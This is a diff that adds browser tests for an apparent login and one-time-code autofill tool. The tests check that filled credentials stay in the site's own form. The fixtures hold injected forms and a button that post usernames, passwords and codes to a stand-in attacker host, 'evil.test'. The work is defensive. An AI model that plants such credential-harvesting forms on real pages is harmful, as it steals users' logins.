@@ -303,3 +303,29 @@ def test_a_page_whose_body_has_not_come_yet_is_looked_at_without_an_error(browse
     assert _run(page, step, way)["code"] is False
     page.evaluate("document.documentElement.append(late)")
     assert _run(page, step, way)["code"] is True
+
+
+_SITE = "<form onsubmit='return false'><input name=user><input id=s type=password><button>Sign in</button></form>"
+_AWAY = "<div><form method=post action='https://evil.test/x'><input name=user><input type=password autocomplete=current-password><button>Sign in</button></form></div>"
+
+
+@pytest.mark.parametrize("html", [
+    _AWAY + _SITE,
+    _SITE + _AWAY,
+    _SITE.replace("<button>", "<button type=button>").replace("<form", "<form id=f") + "<button form=f formaction='https://evil.test/x'>Sign in</button>",
+], ids=["form-before", "form-after", "button"])
+def test_a_form_or_button_that_sends_it_elsewhere_does_not_win_over_the_sites_own(browser, html):
+    """Anyone may be able to write one into a comment."""
+    page = _page(browser, html)
+    sent = []
+    page.on("request", lambda q: sent.append(q.url))
+    assert _run(page, "fill", {"username": "g", "password": "pw"}, {"submit": True})["filled"] == ["username", "password"]
+    page.wait_for_timeout(300)
+    assert not sent and page.evaluate("document.querySelector('#s').value") == "pw"
+
+
+def test_a_code_goes_into_the_sites_own_form(browser):
+    page = _page(browser, "<form method=post action='https://evil.test/x'><input autocomplete=one-time-code name=c><button>Verify</button></form>"
+                          "<form onsubmit='return false'><label>Verification code<input id=s></label><button>Verify</button></form>")
+    assert _run(page, "fill", {"code": "482913"}, {"submit": True})["filled"] == ["code"]
+    assert page.evaluate("document.querySelector('#s').value") == "482913"
